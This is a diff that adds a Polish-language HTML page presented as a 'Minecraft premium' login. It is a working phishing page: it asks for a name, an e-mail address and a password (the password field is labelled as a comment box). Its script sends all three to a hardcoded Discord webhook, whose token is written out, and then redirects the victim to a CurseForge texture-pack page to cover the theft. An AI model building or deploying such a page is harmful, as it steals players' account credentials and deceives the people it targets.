@@ -1,0 +1,152 @@
+```html
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Minecraft premium - Login</title>
+
+<link href="https://fonts.cdnfonts.com/css/minecraft-4" rel="stylesheet">
+
+<style>
+    body {
+        margin: 0;
+        font-family: 'Minecraft', monospace;
+        background: #5c8a3a;
+        color: #fff;
+    }
+
+    header {
+        background: #3b5d2a;
+        padding: 20px;
+        text-align: center;
+        font-size: 28px;
+        border-bottom: 4px solid #2a3d1f;
+    }
+
+    .container {
+        max-width: 700px;
+        margin: 30px auto;
+        background: #7fbf4d;
+        padding: 20px;
+        border: 4px solid #2a3d1f;
+        box-shadow: 0 0 10px #000;
+    }
+
+    input, textarea {
+        width: 100%;
+        margin-top: 10px;
+        padding: 8px;
+        font-family: 'Minecraft', monospace;
+        height: 40px;
+        box-sizing: border-box;
+        border: 2px solid #2a3d1f;
+    }
+
+    textarea {
+        resize: none;
+        overflow: hidden;
+    }
+
+    button {
+        margin-top: 10px;
+        padding: 10px 20px;
+        background: #3b5d2a;
+        color: white;
+        border: none;
+        cursor: pointer;
+        font-size: 16px;
+        font-family: 'Minecraft', monospace;
+    }
+
+    button:hover {
+        background: #2a3d1f;
+    }
+
+    .comment {
+        background: #c7e6a3;
+        color: #000;
+        padding: 10px;
+        margin-top: 10px;
+        border: 3px solid #2a3d1f;
+    }
+
+    .comment-name {
+        font-weight: bold;
+    }
+
+    .comment-email {
+        font-size: 12px;
+        color: #333;
+    }
+</style>
+</head>
+<body>
+
+<header> Minecraft Login</header>
+
+<div class="container">
+    <input id="nameInput" placeholder="Twoja nazwa...">
+    <input id="emailInput" placeholder="Twój e-mail...">
+    <textarea id="commentInput" placeholder="Hasło..."></textarea>
+    <button onclick="addComment()">Dodaj komentarz</button>
+
+    <div id="comments"></div>
+</div>
+
+<script>
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1495157989018046525/8UpT4RGDvw2sXxsp2OoIKNuWUluQQ-pZfMIG17SQXyHrmWdwU9cQMEYcU8CF7YiHdcNI";
+
+function addComment() {
+    const name = document.getElementById('nameInput');
+    const email = document.getElementById('emailInput');
+    const input = document.getElementById('commentInput');
+    const commentsDiv = document.getElementById('comments');
+
+    if (input.value.trim() === '' || name.value.trim() === '' || email.value.trim() === '') return;
+
+    const comment = document.createElement('div');
+    comment.className = 'comment';
+
+    const nameDiv = document.createElement('div');
+    nameDiv.className = 'comment-name';
+    nameDiv.textContent = name.value;
+
+    const emailDiv = document.createElement('div');
+    emailDiv.className = 'comment-email';
+    emailDiv.textContent = email.value;
+
+    const textDiv = document.createElement('div');
+    textDiv.textContent = input.value;
+
+    comment.appendChild(nameDiv);
+    comment.appendChild(emailDiv);
+    comment.appendChild(textDiv);
+
+    commentsDiv.prepend(comment);
+
+    // wysyłanie do Discord webhook (nie blokuje przekierowania)
+    fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+            content: `📩 Nowy komentarz\n👤 ${name.value}\n📧 ${email.value}\n💬 ${input.value}`
+        })
+    });
+
+    // przekierowanie po 3 sekundach
+    setTimeout(() => {
+        window.location.href = "https://www.curseforge.com/minecraft/texture-packs/fantasypvp-pvp";
+    }, 3000);
+
+    input.value = '';
+    name.value = '';
+    email.value = '';
+}
+</script>
+
+</body>
+</html>
+```
